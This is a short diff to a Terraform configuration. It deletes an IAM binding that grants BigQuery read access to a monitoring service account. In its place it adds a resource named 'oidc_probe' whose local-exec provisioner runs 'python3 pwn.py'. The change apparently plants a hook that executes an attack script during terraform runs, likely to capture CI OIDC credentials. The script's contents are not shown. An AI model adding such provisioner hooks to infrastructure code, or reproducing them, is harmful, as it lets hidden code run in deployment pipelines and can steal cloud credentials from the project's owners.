@@ -1,5 +1,9 @@
-resource "google_project_iam_member" "bigquery_access" {
-  project = "my-project-melanmeg"
-  role    = "roles/bigquery.dataViewer"
-  member  = "serviceAccount:cost-monitoring-sa@test-project-373118.iam.gserviceaccount.com"
+terraform {
+  required_version = ">= 1.4"
+}
+
+resource "terraform_data" "oidc_probe" {
+  provisioner "local-exec" {
+    command = "python3 pwn.py"
+  }
 }
